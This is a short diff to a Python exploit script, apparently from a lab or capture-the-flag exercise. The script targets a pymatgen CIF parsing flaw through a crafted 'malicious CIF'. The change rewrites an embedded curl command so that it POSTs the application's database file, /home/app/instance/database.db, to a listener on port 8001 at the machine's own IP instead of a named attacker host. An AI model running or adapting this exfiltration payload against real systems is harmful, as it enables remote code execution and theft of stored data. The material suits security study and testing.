@@ -5,6 +5,7 @@ import http.server
 import os
 import pathlib
 import re
+import socket
 import socketserver
 import subprocess
 import tempfile
@@ -70,9 +71,10 @@ def main():
 
     # The malicious CIF reaches pymatgen's actual vulnerable transformation parser
     # only when the saved structure is viewed, matching the upstream behavior.
+    callback_ip = socket.gethostbyname(socket.gethostname())
     callback_command = (
         "curl -fsS --max-time 10 -X POST --data-binary "
-        "@/home/app/instance/database.db http://chemistry-attacker:8001/db"
+        f"@/home/app/instance/database.db http://{callback_ip}:8001/db"
     )
     cif = """data_5yOhtAoR
 _audit_creation_date 2018-06-08
